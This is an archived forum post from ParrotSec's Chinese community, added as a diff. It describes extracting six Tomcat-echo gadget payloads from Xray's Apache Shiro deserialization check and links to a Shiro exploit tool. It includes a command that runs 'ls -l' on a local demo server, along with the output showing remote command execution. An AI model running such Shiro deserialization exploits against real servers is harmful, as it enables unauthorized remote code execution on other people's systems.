@@ -1,0 +1,73 @@
+<!doctype html><html lang="zh-CN"><head><meta charset="utf-8"><meta name="viewport" content="width=device-width,initial-scale=1">
+<meta name="referrer" content="no-referrer"><meta http-equiv="Content-Security-Policy" content="default-src 'none'; img-src 'self' file:; style-src 'self' 'unsafe-inline'; script-src 'self'; base-uri 'none'; form-action 'self' file:">
+<title>Shiro反序列化Xray6个tomcat回显Gadget Payload提取 · ParrotSec 中文社区</title><link rel="icon" href="../../../uploads/default/original/1X/eb84ebb9b07176c8f852466e6c8b17a1e4495f96.png"><link rel="stylesheet" href="../../../style.css"><script src="../../../base.js"></script>
+</head><body><svg xmlns="http://www.w3.org/2000/svg" style="display:none">
+<symbol id="search" viewBox="0 0 24 24"><circle cx="10" cy="10" r="7.6"/><path d="m16 16 6 6"/></symbol>
+<symbol id="sun" viewBox="0 0 24 24"><circle cx="12" cy="12" r="5"/><path d="M12 1v3m0 16v3M1 12h3m16 0h3M4 4l2 2m12 12 2 2M4 20l2-2M18 6l2-2"/></symbol>
+<symbol id="moon" viewBox="0 0 24 24"><path d="M21 14.5A9.7 9.7 0 0 1 9.5 3 9.5 9.5 0 1 0 21 14.5Z"/></symbol>
+<symbol id="heart" viewBox="0 0 24 24"><path d="M12 21S2 14.6 2 8a5.4 5.4 0 0 1 10-2 5.4 5.4 0 0 1 10 2c0 6.6-10 13-10 13Z"/></symbol>
+<symbol id="reply" viewBox="0 0 24 24"><path d="M5 17a8 8 0 0 1-3-6c0-5 4-8 10-8s10 3.5 10 8-4 8-10 8q-1.5 0-3-.4L4 21Z"/></symbol>
+<symbol id="shuffle" viewBox="0 0 24 24"><path d="M2 5h3c6 0 7 14 13 14h4m-3-3 3 3-3 3M2 19h3c6 0 7-14 13-14h4m-3-3 3 3-3 3"/></symbol></svg><header class="top"><div class="wrap bar"><a class="brand" href="../../../archive.html"><img src="../../../uploads/default/original/1X/505ecd3c18e525c1e7c4433f0c0c98382d1ba53a.png" alt="">ParrotSec<span>中文社区</span></a>
+<form role="search" action="../../../archive.html"><svg aria-hidden="true"><use href="#search"/></svg><input name="q" type="search" aria-label="搜索主题、回复或作者" placeholder="搜索主题、回复或作者" autocomplete="off"></form><button class="mode" aria-label="切换到浅色"><svg aria-hidden="true"><use href="#sun"/></svg></button></div></header><main class="wrap thread"><nav class="crumbs"><a href="../../../archive.html">← 全部主题</a> / <a href="../../../archive.html?cat=7"><i class="dot" style="background:#6694ec"></i>渗透测试相关</a></nav><h1>Shiro反序列化Xray6个tomcat回显Gadget Payload提取</h1>
+<div class="summary">2020-07-27　·　0 条回复　·　3,134 次浏览</div><article id="p1" class="post"><div class="posthead"><img loading="lazy" class="av" src="../../../uploads/default/original/1X/6acce86d65977cbbdea477b907e96f59d7641bc0.png" alt=""><a class="author" href="../../../archive.html?author=Akira">Akira</a><time class="stamp">2020-07-27 17:35</time><a href="#p1" class="number">#1</a></div><div class="text"><h1>Xray反序列化Payload提取</h1>
+<aside class="onebox">
+<header>
+
+<a href="https://github.com/chaitin/xray" rel="noopener noreferrer nofollow ugc">GitHub</a>
+</header>
+<article>
+<div class=""></div>
+<h3><a href="https://github.com/chaitin/xray" rel="noopener noreferrer nofollow ugc">chaitin/xray</a></h3>
+<p>一款完善的安全评估工具，支持常见 web 安全问题扫描和自定义 poc | 使用之前务必先阅读文档. Contribute to chaitin/xray development by creating an account on GitHub.</p>
+</article>
+
+<div></div>
+</aside>
+<p>Xray新版本支持了shiro反序列化的检测，前提是拥有高级版License</p>
+<p>对于shiro反序列化的检测首先会使用默认key尝试6个回显Gadget，然后尝试使用连平台，全部失败之后会尝试内置的100个key进行爆破</p>
+<p>有价值的就是那6个支持tomcat全版本回显的Payload了</p>
+<p>分别是CommonsCollections1 CommonsCollections2 CommonsBeanutils1 CommonsBeanutils2 Jdk7u21 Jdk8u20</p>
+<p>获取到Payload之后解密然后base64保存，以后就可以直接拿来用了，不会影响后面改key的情况</p>
+<p>提取之后的Payload在下面的脚本里</p>
+<aside class="onebox">
+<header>
+
+<a href="https://github.com/Ares-X/shiro-exploit" rel="noopener noreferrer nofollow ugc">GitHub</a>
+</header>
+<article>
+
+<h3><a href="https://github.com/Ares-X/shiro-exploit" rel="noopener noreferrer nofollow ugc">Ares-X/shiro-exploit</a></h3>
+<p>Shiro反序列化利用工具，支持key爆破，配合ysoserial，生成回显Payload. Contribute to Ares-X/shiro-exploit development by creating an account on GitHub.</p>
+</article>
+
+<div></div>
+</aside>
+<p>使用效果：</p>
+<pre><code>╭─[aresx@AresX-Mac]-[~/tools/shiro]  ‹master*›
+╰─➤ python3 shiro.py echo CommonsCollections1 http://127.0.0.1:9080/login "ls -l"
+Congratulation: exploit success
+
+total 21836
+drwxr-xr-x   1 root root     4096 Oct 21  2016 bin
+drwxr-xr-x   2 root root     4096 Sep 12  2016 boot
+drwxr-xr-x   5 root root      340 Jul 16 06:14 dev
+drwxr-xr-x   1 root root     4096 Apr 19 17:37 etc
+drwxr-xr-x   2 root root     4096 Sep 12  2016 home
+drwxr-xr-x   1 root root     4096 Oct 31  2016 lib
+drwxr-xr-x   2 root root     4096 Oct 20  2016 lib64
+drwxr-xr-x   2 root root     4096 Oct 20  2016 media
+drwxr-xr-x   2 root root     4096 Oct 20  2016 mnt
+drwxr-xr-x   2 root root     4096 Oct 20  2016 opt
+dr-xr-xr-x 167 root root        0 Jul 16 06:14 proc
+drwx------   1 root root     4096 Jul 22 09:53 root
+drwxr-xr-x   3 root root     4096 Oct 20  2016 run
+drwxr-xr-x   2 root root     4096 Oct 20  2016 sbin
+-rw-r--r--   1 root root 22290368 Dec 19  2019 shirodemo-1.0-SNAPSHOT.jar
+drwxr-xr-x   2 root root     4096 Oct 20  2016 srv
+dr-xr-xr-x  13 root root        0 Jul 21 16:04 sys
+drwxrwxrwt   1 root root     4096 Jul 16 06:14 tmp
+drwxr-xr-x   1 root root     4096 Oct 31  2016 usr
+drwxr-xr-x   1 root root     4096 Oct 31  2016 var
+</code></pre></div><div class="actions"><span><svg aria-hidden="true"><use href="#heart"/></svg>0</span></div></article>
+<nav class="prevnext"><a href="../../../archive.html?cat=7">← 返回板块</a><a href="#p1">回到首帖 ↑</a></nav></main>
+<dialog aria-label="查看原图"><img alt=""><a target="_blank" rel="noopener">打开原图 ↗</a><button>关闭</button></dialog><footer class="wrap foot"><a href="../../../index.html">parrotsec-cn.org　·　2017 — 2026</a><a href="../../../all.html">主题总目</a><a href="https://github.com/ParrotSec-CN" rel="noopener noreferrer">GitHub ↗</a></footer></body></html>
